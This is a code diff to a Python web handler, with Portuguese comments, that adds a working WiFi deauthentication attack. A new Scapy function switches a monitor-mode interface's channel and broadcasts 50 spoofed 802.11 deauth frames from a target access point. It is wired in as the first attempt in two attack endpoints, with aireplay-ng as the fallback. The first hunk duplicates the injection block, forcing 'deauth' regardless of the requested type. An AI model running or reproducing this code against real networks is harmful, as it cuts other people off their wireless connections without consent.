@@ -4316,6 +4316,20 @@ class Handler(BaseHTTPRequestHandler):
             return self._erro(400, f"MAC inválido: {mac}")
 
         try:
+            # 🔥 TENTAR COM SCAPY PRIMEIRO (funciona com WPA2 sem auth)
+            self.app.log.debug(f"Tentando injeção scapy: {bssid} canal {canal}", extra=L("ATAQUE"))
+            if self._injetar_com_scapy(bssid, iface_monitor, canal, tipo):
+                self._json({"ok": True, "mensagem": f"✅ Injeção com Scapy bem-sucedida (50 pacotes)"})
+                return
+
+            # Fallback: aireplay-ng
+            # 🔥 TENTAR COM SCAPY PRIMEIRO (funciona com WPA2)
+            self.app.log.debug(f"Desassoc scapy: {bssid} -> {mac} canal {canal}", extra=L("ATAQUE"))
+            if self._injetar_com_scapy(bssid, iface_monitor, canal, "deauth"):
+                self._json({"ok": True, "mensagem": f"✅ Desassociação com Scapy bem-sucedida (50 pacotes deauth)"})
+                return
+
+            # Fallback: aireplay-ng
             if not shutil.which("aireplay-ng"):
                 return self._erro(500, "aireplay-ng não instalado (apt install aircrack-ng)")
 
@@ -4403,11 +4417,36 @@ class Handler(BaseHTTPRequestHandler):
         except:
             return 'wlan0mon'
 
+    def _injetar_com_scapy(self, bssid, iface_monitor, canal, tipo="deauth"):
+        """Injeta pacotes com Scapy (funciona com WPA2 sem autenticação)"""
+        try:
+            from scapy.all import Dot11, Dot11Deauth, RadioTap, sendp
+
+            # Configurar canal
+            subprocess.run(["iwconfig", iface_monitor, "channel", str(canal)], capture_output=True, timeout=5)
+            time.sleep(0.5)
+
+            # Criar pacote de deauth
+            dot11 = Dot11(addr1="ff:ff:ff:ff:ff:ff", addr2=bssid, addr3=bssid)
+            deauth = Dot11Deauth(reason=7)  # reason 7 = CLASS3_FRAME_FROM_NONAUTH_STA
+            frame = RadioTap()/dot11/deauth
+
+            # Enviar 50 pacotes
+            self.app.log.debug(f"Injetando 50 deauth frames com scapy no canal {canal}", extra=L("ATAQUE"))
+            sendp(frame, iface=iface_monitor, count=50, verbose=False, inter=0.1)
+
+            return True
+        except ImportError:
+            return False
+        except Exception as e:
+            self.app.log.error(f"Erro scapy: {str(e)}", extra=L("ATAQUE"))
+            return False
+
     def _post_injetar_pacote(self, d, tok):
         """Injeta pacotes WiFi (beacon, probe, deauth, etc)"""
         tipo = str(d.get("tipo") or "").strip().lower()
         bssid = str(d.get("bssid") or "").strip().upper()
-        canal = str(d.get("canal") or "6").strip()  # Canal padrão: 6
+        canal = str(d.get("canal") or "1").strip()  # Canal padrão: 1
         iface_monitor = str(d.get("iface_monitor") or "").strip() or self._detectar_monitor_iface()
 
         if not bssid or not tipo:
@@ -4427,6 +4466,13 @@ class Handler(BaseHTTPRequestHandler):
             return self._erro(400, f"Tipo de pacote inválido. Use: {', '.join(tipos_validos.keys())}")
 
         try:
+            # 🔥 TENTAR COM SCAPY PRIMEIRO (funciona com WPA2 sem auth)
+            self.app.log.debug(f"Tentando injeção scapy: {bssid} canal {canal}", extra=L("ATAQUE"))
+            if self._injetar_com_scapy(bssid, iface_monitor, canal, tipo):
+                self._json({"ok": True, "mensagem": f"✅ Injeção com Scapy bem-sucedida (50 pacotes)"})
+                return
+
+            # Fallback: aireplay-ng
             if not shutil.which("aireplay-ng"):
                 return self._erro(500, "aireplay-ng não instalado (apt install aircrack-ng)")
 
